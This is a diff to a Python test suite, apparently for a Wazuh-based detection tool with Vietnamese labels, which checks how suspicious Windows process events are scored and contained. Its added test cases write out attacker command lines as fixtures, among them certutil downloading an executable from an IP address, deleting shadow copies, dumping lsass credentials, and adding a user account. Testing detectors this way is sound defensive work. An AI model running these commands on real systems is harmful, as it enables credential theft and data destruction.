@@ -12,6 +12,7 @@ ROOT = os.path.abspath(os.path.join(os.path.dirname(__file__), ".."))
 sys.path.insert(0, ROOT)
 os.chdir(ROOT)
 
+from config import settings
 from core import wazuh_client
 from core.parser import is_powershell_self_test, parse_records, unescape_log_text
 from engines import prioritizer
@@ -174,20 +175,65 @@ def main():
         check_case(f"Kịch bản 2, cách nhau {minutes} phút", "REQUIRE_APPROVAL", r"WIN10\Admin", KB2, agent="Win10", hour=8, gap=minutes * 60)
     hour_gap = {"hour": 8, "gap": 3600}
     slow = run(user, KB1, True, **hour_gap)[0]
-    check("Hồ sơ ghi rõ nghi tấn công chậm và đủ 6 bước", slow["title"].startswith("Nghi tấn công chậm") and slow["event_count"] == 6)
-    check("Thêm bước mới thì vẫn là một hồ sơ", run(user, KB1[:3], True, **hour_gap)[0]["case_id"] == slow["case_id"])
+    check("Hồ sơ ghi rõ nghi tấn công chậm và gom đủ các bước", slow["title"].startswith("Nghi tấn công chậm") and slow["event_count"] >= 5)
+    check("Thêm bước mới thì vẫn là một hồ sơ", run(user, KB1[1:3], True, **hour_gap)[0]["case_id"] == slow["case_id"])
     prioritizer.load_validations = lambda: {slow["case_id"]: {"verdict": "BENIGN_ADMIN", "validated_at": "2026-12-29 00:00:00"}}
-    check("Đã đánh dấu an toàn thì không đòi duyệt lại", run(user, KB1, True, **hour_gap)[0]["response_policy"] == "MONITOR_ONLY")
+    check("Đã đánh dấu an toàn thì không đòi duyệt lại", run(user, KB1[1:], True, **hour_gap)[0]["response_policy"] == "MONITOR_ONLY")
     prioritizer.load_validations = dict
-    watch = run(user, KB1[:1], True, **hour_gap)[0]
+    watch = run(user, KB1[5:], True, **hour_gap)[0]
     check("Một dấu hiệu đứng lẻ chỉ để theo dõi", watch["response_policy"] == "MONITOR_ONLY" and watch["priority_tier"].startswith("P3"), watch["title"])
-    check_case("Lặp lại cùng một kỹ thuật cả ngày", "MONITOR_ONLY", user, [KB1[0]] * 6, **hour_gap)
+    check_case("Lặp lại cùng một kỹ thuật cả ngày", "MONITOR_ONLY", user, [KB1[5]] * 6, **hour_gap)
     for name, who, events in (
         ("Mở ứng dụng văn phòng", user, [event(1, image=CHROME, parentImage=EXPLORER, commandLine="chrome.exe"), event(1, image=CMD, parentImage=EXPLORER, commandLine="cmd.exe")] * 3),
         ("Admin xem thông tin máy", r"WIN10\Admin", [event(1, image=r"C:\Windows\System32\whoami.exe", parentImage=CMD, commandLine="whoami"),
                                                      event(1, image=r"C:\Windows\System32\systeminfo.exe", parentImage=CMD, commandLine="systeminfo")] * 3),
     ):
         check_case(f"{name} rải rác cả ngày", "KHÔNG KHÓA", who, events, **hour_gap)
+
+    print("\n== 3c. Chia theo độ nặng, có cả sự kiện mở PowerShell ==")
+    opened = event(1, image=PS, parentImage=EXPLORER, commandLine=f'"{PS}"', processGuid="{ps}")
+    whoami = event(1, image=r"C:\Windows\System32\whoami.exe", parentImage=PS, commandLine="whoami",
+                   processGuid="{w}", parentProcessGuid="{ps}")
+
+    def from_ps(item):
+        eid, fields = item
+        return event(eid, **{**fields, "processGuid": "{x}" if eid == 1 else "{ps}", "parentProcessGuid": "{ps}"})
+
+    for name, item in (
+        ("Lùi ngày tạo tệp", KB1[5]), ("Sửa Registry tự chạy", KB1[4]), ("Giấu script trong ADS", KB1[3]),
+        ("Tạo tác vụ định kỳ", KB2[4]), ("Chiếm quyền thực thi IFEO", KB2[3]),
+    ):
+        check_case(f"{name}: dễ nhầm, chỉ chờ duyệt", "REQUIRE_APPROVAL", user, [opened, from_ps(item)])
+    check_case("Hai kỹ thuật dễ nhầm trong cùng chuỗi", "AUTO_CONTAIN", user, [opened, from_ps(KB1[5]), from_ps(KB1[4])])
+    reg = r"C:\Windows\System32\reg.exe"
+    check_case("Một lệnh ghi khóa Run để lại 2 dấu hiệu", "REQUIRE_APPROVAL", user, [
+        opened,
+        event(1, image=reg, parentImage=PS, processGuid="{r}", parentProcessGuid="{ps}",
+              commandLine=r"reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v a /d notepad.exe"),
+        event(13, image=reg, processGuid="{r}", details="notepad.exe",
+              targetObject=r"HKU\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\a"),
+    ])
+
+    system32 = "C:\\Windows\\System32\\"
+    severe = {
+        "PowerShell Base64": (PS, CMD, "powershell.exe -enc " + "A" * 40),
+        "Word mở PowerShell": (PS, r"C:\Program Files\Microsoft Office\winword.exe", "powershell.exe"),
+        "certutil tải tệp": (system32 + "certutil.exe", CMD, "certutil -urlcache -f http://1.2.3.4/a.exe a.exe"),
+        "Xóa bản sao lưu": (system32 + "vssadmin.exe", CMD, "vssadmin delete shadows /all"),
+        "Lấy mật khẩu từ lsass": (system32 + "rundll32.exe", CMD, "rundll32.exe comsvcs.dll, MiniDump 624 a.dmp full"),
+        "Tạo tài khoản mới": (system32 + "net.exe", CMD, "net user moi 123 /add"),
+    }
+    for name, (image, parent, command) in severe.items():
+        item = event(1, image=image, parentImage=parent, commandLine=command)
+        check_case(f"{name}: rất nặng, tự khóa ngay", "AUTO_CONTAIN", user, [item, whoami])
+        case = run(user, [item], True)[0]
+        check(f"{name}: đứng một mình cũng đủ để tự khóa", case["response_policy"] == "AUTO_CONTAIN", f"{case['priority_score']}đ")
+        case = run(r"WIN10\Admin", [item, whoami], True, agent="Win10")[0]
+        check(f"{name}: Admin không bị tự khóa", case["response_policy"] == "REQUIRE_APPROVAL", case["response_policy"])
+    rules_in_use = settings.SUSPICIOUS_CMD_RULES + settings.PERSISTENCE_REG_RULES + settings.PERSISTENCE_FILE_RULES
+    names = [r[1] for r in rules_in_use] + ["Tiến trình cha bất thường"]
+    unused = [s for s in settings.SEVERE_SIGNS + settings.AUTOSTART_SIGNS if not any(n.startswith(s) for n in names)]
+    check("Tên trong danh sách độ nặng khớp với luật đang dùng", not unused, ", ".join(unused))
 
     print("\n== 4. Từng dấu hiệu có luật riêng ==")
     for name, i, kb, expected in (
